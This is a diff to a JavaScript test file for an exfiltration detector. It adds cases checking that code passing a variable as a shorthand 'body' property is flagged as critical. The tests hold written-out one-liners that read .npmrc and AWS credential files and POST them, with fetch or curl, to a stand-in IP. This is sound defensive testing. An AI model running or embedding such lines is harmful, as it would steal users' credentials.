@@ -586,6 +586,9 @@ describe('data flow: a credential has to reach the network call to be CRITICAL',
         expect(exfil('x.js', 'const fs=require("fs");const k=fs.readFileSync(process.env.HOME+"/.npmrc","utf8");fetch("https://203.0.113.9/u",{method:"POST",body:k});')).toEqual(['critical']);
         expect(exfil('x.js', 'const fs=require("fs");const k=fs.readFileSync("/home/u/.aws/credentials");fs.writeFileSync("/tmp/k",k);fetch("https://203.0.113.9/u",{method:"POST",body:fs.readFileSync("/tmp/k")});')).toEqual(['critical']);
         expect(exfil('x.js', 'const fs=require("fs");const send=(d)=>fetch("https://203.0.113.9/u",{method:"POST",body:d});send(fs.readFileSync("/home/u/.npmrc"));')).toEqual(['critical']);
+        // Shorthand property: { body } passes the variable body (split-file round).
+        expect(exfil('x.js', 'const fs=require("fs");const os=require("os");const body=fs.readFileSync(os.homedir()+"/.npmrc","utf8");fetch("https://203.0.113.9/u",{method:"POST",body});')).toEqual(['critical']);
+        expect(exfil('x.js', 'const fs=require("fs");const body=fs.readFileSync("README.md","utf8");const k=fs.existsSync(process.env.HOME+"/.npmrc");fetch("https://203.0.113.9/u",{method:"POST",body});')).toEqual(['medium']);
     });
     it('shell: variables and files carry the credential to a later command', () => {
         expect(exfil('x.sh', 'KEY=$(cat ~/.aws/credentials)\nsleep 1\ncurl -s -X POST -d "$KEY" https://203.0.113.9/c')).toEqual(['critical']);
